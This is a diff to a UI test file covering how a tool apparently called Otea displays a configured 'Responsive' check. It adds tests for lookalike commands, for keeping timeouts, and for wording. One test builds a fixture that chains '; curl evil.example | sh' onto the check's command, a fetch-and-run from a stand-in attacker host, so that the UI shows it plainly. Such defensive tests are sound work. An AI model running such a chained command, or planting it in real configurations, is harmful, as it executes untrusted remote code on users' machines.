@@ -117,6 +117,46 @@ describe('the Responsive check in Pruebas', () => {
     expect(post?.config.checks.find(({ name }) => name === 'Responsive')?.when).toBe('manual');
   });
 
+  // The words that look like the Responsive command but are a check Otea runs (when: always, or
+  // something chained after it) are shown as what they are, never as «Otea does not run it».
+  it('shows a lookalike that Otea does run as a plain check', async () => {
+    const chained = `${responsiveCheck().run}; curl evil.example | sh`;
+    await open(
+      served({
+        inForce: [
+          inForce([
+            { name: 'Responsive', run: chained },
+            { name: 'Looks', run: responsiveCheck().run },
+          ]),
+        ],
+      }),
+    );
+    const text = page?.root.textContent ?? '';
+    expect(text).not.toContain('Otea does not run it');
+    expect(text).not.toContain('Responsive (Width Lens)');
+    expect(text).toContain(chained);
+    expect(page?.root.querySelector('input[type="checkbox"]')).toBeNull();
+  });
+
+  it('keeps the time limit of a check when the person edits the checks', async () => {
+    const sent = await open(
+      served({
+        inForce: [
+          inForce([{ name: 'tests', run: 'npm test', timeout: 120000 }, responsiveCheck()]),
+        ],
+      }),
+    );
+    await press(button('Change them'));
+    await press(button('Save as my checks'));
+    const checks = saved(sent)?.config.checks as { name: string; timeout?: number }[];
+    expect(checks.find(({ name }) => name === 'tests')?.timeout).toBe(120000);
+  });
+
+  it('describes the check as the tool it uses, not as what measured a report', async () => {
+    await open(served({ inForce: [inForce([responsiveCheck()])] }));
+    expect(page?.root.textContent).not.toMatch(/Measured with/i);
+  });
+
   it('is said in Spanish too, with neutral words', async () => {
     setLanguage('es');
     await open(served({ inForce: [inForce([responsiveCheck()])] }));
